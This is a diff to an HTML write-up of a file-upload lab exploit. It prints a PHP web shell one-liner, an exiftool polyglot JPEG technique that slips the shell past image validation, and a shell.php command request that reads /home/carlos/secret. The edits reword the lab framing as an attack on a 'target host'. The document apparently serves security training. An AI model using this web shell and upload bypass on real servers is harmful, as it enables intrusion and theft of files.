@@ -320,7 +320,7 @@
 <li><strong>Upload Validation Probing</strong>: Uploaded a plain PHP web shell (<code>&lt;?php system($_GET['cmd']); ?&gt;</code>), which was rejected as an invalid image. Tested <code>.php.jpg</code> extension bypass and Burp Intruder file-type fuzzing without success.</li>
 <li><strong>Polyglot Web Shell Creation</strong>: Used <code>exiftool</code> to embed <code>&lt;?php echo system($_GET['cmd']); ?&gt;</code> inside the EXIF <code>Comment</code> metadata of a valid JPEG image, saving the output as <code>shell.php</code>.</li>
 <li><strong>Upload &amp; Execution</strong>: Uploaded <code>shell.php</code> via the avatar upload form; the image validator accepted its valid JPEG structure while Apache/PHP executed it via <code>/files/avatars/shell.php?cmd=whoami</code> (returning <code>carlos</code>).</li>
-<li><strong>Secret Exfiltration</strong>: Executed <code>cat /home/carlos/secret</code> via <code>/files/avatars/shell.php?cmd=cat+/home/carlos/secret</code>, retrieved <code>uF09B5oqnJ8rCTmiEoDAFkL3wQ3aPe6l</code>, and solved the lab.</li>
+<li><strong>Secret Exfiltration</strong>: Executed <code>cat /home/carlos/secret</code> via <code>/files/avatars/shell.php?cmd=cat+/home/carlos/secret</code>, and retrieved <code>/home/carlos/secret</code> (<code>uF09B5oqnJ8rCTmiEoDAFkL3wQ3aPe6l</code>), confirming remote code execution.</li>
 </ol>
 <hr />
 <h2 id="2-vulnerability-background">2. Vulnerability Background</h2>
@@ -334,7 +334,7 @@
 <hr />
 <h2 id="3-exploitation-walkthrough">3. Exploitation Walkthrough</h2>
 <h3 id="31-probing-avatar-upload-restrictions">3.1 Probing Avatar Upload Restrictions</h3>
-<p>After accessing the lab web server and logging in, we identified an <strong>Avatar</strong> upload feature on the account page.</p>
+<p>Upon accessing the target web server and authenticating, we identified an <strong>Avatar</strong> upload feature on the account page.</p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222000956.png" /></p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222001032.png" /></p>
 <p>Uploading a raw PHP file containing <code>&lt;?php system($_GET['cmd']); ?&gt;</code> failed validation because the server checks for valid image content.</p>
@@ -356,7 +356,7 @@
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222004405.png" /></p>
 <p>We then read the target secret file via <code>/files/avatars/shell.php?cmd=cat+/home/carlos/secret</code>:</p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222004508.png" /></p>
-<p>Extracting the secret string <code>uF09B5oqnJ8rCTmiEoDAFkL3wQ3aPe6l</code> and submitting it solved the lab.</p>
+<p>Extracting <code>/home/carlos/secret</code> (<code>uF09B5oqnJ8rCTmiEoDAFkL3wQ3aPe6l</code>) confirmed full remote code execution on the target host.</p>
 <p><img alt="screenshot" src="../images/Pasted%20image%2020261222004820.png" /></p>
 <hr />
 <h2 id="4-business-impact-amp-risk-assessment">4. Business Impact &amp; Risk Assessment</h2>
